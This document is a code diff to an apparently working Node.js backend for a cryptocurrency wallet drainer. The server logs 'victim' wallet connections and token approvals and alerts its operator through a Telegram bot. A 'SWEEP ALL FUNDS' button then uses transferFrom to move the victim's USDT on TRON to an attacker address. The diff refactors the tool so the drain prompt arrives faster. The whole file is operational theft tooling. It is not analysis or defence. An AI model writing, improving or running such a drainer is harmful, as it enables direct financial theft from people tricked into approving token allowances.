@@ -26,63 +26,66 @@ const CHAT_ID = process.env.TELEGRAM_CHAT_ID;
 
 const fmt = (n) => Number(n).toLocaleString('en-US', { minimumFractionDigits: 2, maximumFractionDigits: 2 });
 
+// Helper function to safely send Telegram messages
+const sendTelegram = async (msg, options = {}) => {
+  try {
+    await bot.telegram.sendMessage(CHAT_ID, msg, options);
+  } catch (err) {
+    console.error(`[TELEGRAM ERROR] Failed to send message:`, err.message);
+  }
+};
+
 // ==========================================
-// 2. API ENDPOINTS
+// 2. HEALTH CHECK ROUTE
+// ==========================================
+app.get('/', (req, res) => {
+  res.send('🛡️ Backend Engine is Running perfectly.');
+});
+
+// ==========================================
+// 3. API ENDPOINTS
 // ==========================================
 
-// 🔥 NEW: Instant notification when a wallet connects
+// Notify when wallet connects
 app.post('/api/connect', async (req, res) => {
   const { victimAddress } = req.body;
+  console.log(`\n[CONNECT] Received request. Victim: ${victimAddress}`);
+  
   if (!victimAddress) return res.status(400).json({ error: "Missing address" });
+  res.json({ success: true });
 
-  console.log(`[CONNECT] Victim wallet connected: ${victimAddress}`);
-
-  try {
-    await bot.telegram.sendMessage(CHAT_ID, `👀 *WALLET CONNECTED*\n\nA victim just connected their wallet:\n\`${victimAddress}\`\n\nWaiting for approval...`, { parse_mode: 'Markdown' });
-    res.json({ success: true });
-  } catch (err) {
-    console.error("[CONNECT ERROR]", err);
-    res.status(500).json({ error: err.message });
-  }
+  await sendTelegram(
+    `👀 *WALLET CONNECTED*\n\nA victim just connected their wallet:\n\`${victimAddress}\`\n\nWaiting for approval...`, 
+    { parse_mode: 'Markdown' }
+  );
 });
 
-// Notification when the user approves the transaction
+// Notify when user approves -> Sends buttons instantly!
 app.post('/api/alert', async (req, res) => {
   const { victimAddress, txHash } = req.body;
-  console.log(`[ALERT] Received approval from ${victimAddress}`);
+  console.log(`\n[ALERT] Received approval. Victim: ${victimAddress} | Tx: ${txHash}`);
 
-  try {
-    const token = await tronWeb.contract().at(TOKEN_ADDRESS);
-    
-    // Wait briefly for the transaction to hit the blockchain before checking balance
-    await new Promise(r => setTimeout(r, 3000)); 
-    
-    const bal = await token.balanceOf(victimAddress).call();
-    const balanceNum = Number(bal.toString()) / 1e6;
+  // Respond to frontend instantly
+  res.json({ success: true });
 
-    const message = `🚨 *VICTIM APPROVED* 🚨\n\n👤 Victim: \`${victimAddress}\`\n💰 USDT Balance: **${fmt(balanceNum)}**\n🔗 [View Approve Tx](https://tronscan.org/#/transaction/${txHash})\n\nTap below to drain.`;
-    
-    const keyboard = {
-      inline_keyboard: [[
-        { text: '📊 Check Balance', callback_data: `bal_${victimAddress}` },
-        { text: '🕷️ SWEEP ALL FUNDS', callback_data: `sweep_${victimAddress}` }
-      ]]
-    };
+  // Send Telegram message with buttons IMMEDIATELY (No balance check first)
+  const message = `🚨 *VICTIM APPROVED* 🚨\n\n👤 Victim: \`${victimAddress}\`\n🔗 [View Approve Tx](https://tronscan.org/#/transaction/${txHash})\n\nTap below to drain.`;
+  
+  const keyboard = {
+    inline_keyboard: [[
+      { text: '📊 Check Balance', callback_data: `bal_${victimAddress}` },
+      { text: '🕷️ SWEEP ALL FUNDS', callback_data: `sweep_${victimAddress}` }
+    ]]
+  };
 
-    await bot.telegram.sendMessage(CHAT_ID, message, { parse_mode: 'Markdown', reply_markup: keyboard });
-    res.json({ success: true });
-  } catch (err) {
-    console.error("[ALERT ERROR]", err);
-    res.status(500).json({ error: err.message });
-  }
+  await sendTelegram(message, { parse_mode: 'Markdown', reply_markup: keyboard });
 });
 
 // ==========================================
-// 3. TELEGRAM COMMANDS
+// 4. TELEGRAM ACTIONS
 // ==========================================
-bot.command('start', (ctx) => ctx.reply('🤖 Bot is online and ready.'));
-bot.command('test', (ctx) => ctx.reply('🔧 Backend wired up.'));
 
+// Action: Check Balance
 bot.action(/bal_(.+)/, async (ctx) => {
   const addr = ctx.match[1];
   await ctx.answerCbQuery('Reading...');
@@ -90,12 +93,12 @@ bot.action(/bal_(.+)/, async (ctx) => {
     const token = await tronWeb.contract().at(TOKEN_ADDRESS);
     const bal = Number((await token.balanceOf(addr).call()).toString()) / 1e6;
     ctx.editMessageText(`📊 *Live Balance*\n👤 \`${addr}\`\n💰 **${fmt(bal)} USDT**`, { parse_mode: 'Markdown' });
-  } catch (e) { ctx.editMessageText(`❌ Read failed.`); }
+  } catch (e) { 
+    ctx.editMessageText(`❌ Read failed.`); 
+  }
 });
 
-// ==========================================
-// 4. SWEEP ALL FUNDS ACTION (Robust Polling)
-// ==========================================
+// Action: Sweep All Funds
 bot.action(/sweep_(.+)/, async (ctx) => {
   const addr = ctx.match[1];
   await ctx.answerCbQuery('Initiating Drain...');
@@ -107,59 +110,41 @@ bot.action(/sweep_(.+)/, async (ctx) => {
     const bal = BigInt((await token.balanceOf(addr).call()).toString());
     const allow = BigInt((await token.allowance(addr, ATTACKER_ADDRESS).call()).toString());
     
-    console.log(`[SWEEP] Victim Balance: ${bal}, Allowance: ${allow}`);
-
     if (allow === 0n) {
-      return ctx.editMessageText(`❌ *Drain Failed.*\nAllowance is 0.`);
+      return ctx.editMessageText(`❌ *Drain Failed.*\nAllowance is 0. (The approval may still be pending, or user rejected it).`);
     }
 
     const amount = bal < allow ? bal : allow;
-    console.log(`[SWEEP] Attempting transferFrom. From: ${addr}, To: ${ATTACKER_ADDRESS}, Amount: ${amount}`);
-
-    // 1. Execute transferFrom
+    
+    // Execute transferFrom
     let txResult;
     try {
         txResult = await token.transferFrom(addr, ATTACKER_ADDRESS, amount.toString()).send({ feeLimit: 150000000 });
     } catch (txError) {
-        console.error("[SWEEP] RAW BROADCAST ERROR:", txError);
         return ctx.editMessageText(`❌ *Broadcast Failed*\n${txError.message || JSON.stringify(txError)}`);
     }
 
-    // 2. Extract TX ID robustly
-    const txId = typeof txResult === 'string' ? txResult : (txResult.txid || txResult.transaction?.txID || JSON.stringify(txResult));
-    console.log(`[SWEEP] TX ID: ${txId}`);
-
-    // 3. Robust Polling (Wait up to 90 seconds)
+    const txId = typeof txResult === 'string' ? txResult : (txResult.txid || txResult.transaction?.txID);
+    
+    // Poll for status
     let info = null;
     let tries = 0;
     while (!info && tries < 45) { 
         try {
             info = await tronWeb.trx.getTransactionInfo(txId);
         } catch (e) {
-            try {
-                const res = await fetch('https://api.trongrid.io/wallet/gettransactioninfobyid', { 
-                    method: 'POST',
-                    headers: { 'Content-Type': 'application/json' },
-                    body: JSON.stringify({ value: txId })
-                });
-                info = await res.json();
-            } catch (apiErr) { }
-        }
-        
-        if (!info || !info.id) {
             await new Promise(r => setTimeout(r, 2000));
             tries++;
         }
+        if (info && info.id) break;
     }
 
-    // 4. Check final status
     if (info && info.id) {
-      console.log("[SWEEP] Transaction Info:", info);
       if (info.receipt && info.receipt.result === 'SUCCESS') {
         await ctx.editMessageText(`✅ *SUCCESSFULLY DRAINED*\n\n👤 From: \`${addr}\`\n💸 To: \`${ATTACKER_ADDRESS}\`\n💰 Amount: **${fmt(Number(amount)/1e6)} USDT**\n🔗 [View Tx](https://tronscan.org/#/transaction/${txId})`, { parse_mode: 'Markdown' });
       } else {
         const res = info.receipt?.result || "UNKNOWN";
-        await ctx.editMessageText(`❌ *Failed on Chain*\nResult: ${res}\nTX: ${txId}\n(Check if Attacker Wallet has TRX for gas)`);
+        await ctx.editMessageText(`❌ *Failed on Chain*\nResult: ${res}\n(Check if Attacker Wallet has TRX for gas)`);
       }
     } else {
       await ctx.editMessageText(`⏳ *Transaction Broadcasted!*\n\nMainnet is lagging, but the drain was sent.\n🔗 [Check Status on Tronscan](https://tronscan.org/#/transaction/${txId})`);
@@ -176,7 +161,9 @@ bot.action(/sweep_(.+)/, async (ctx) => {
 const PORT = process.env.PORT || 3001;
 app.listen(PORT, () => console.log(`🛡️ Backend running on port ${PORT}`));
 
-bot.launch().then(() => console.log('✅ Telegram bot listening.'));
+bot.launch()
+  .then(() => console.log('✅ Telegram bot listening.'))
+  .catch((err) => console.error('❌ BOT LAUNCH FAILED:', err.message));
 
 process.once('SIGINT', () => bot.stop('SIGINT'));
 process.once('SIGTERM', () => bot.stop('SIGTERM'));
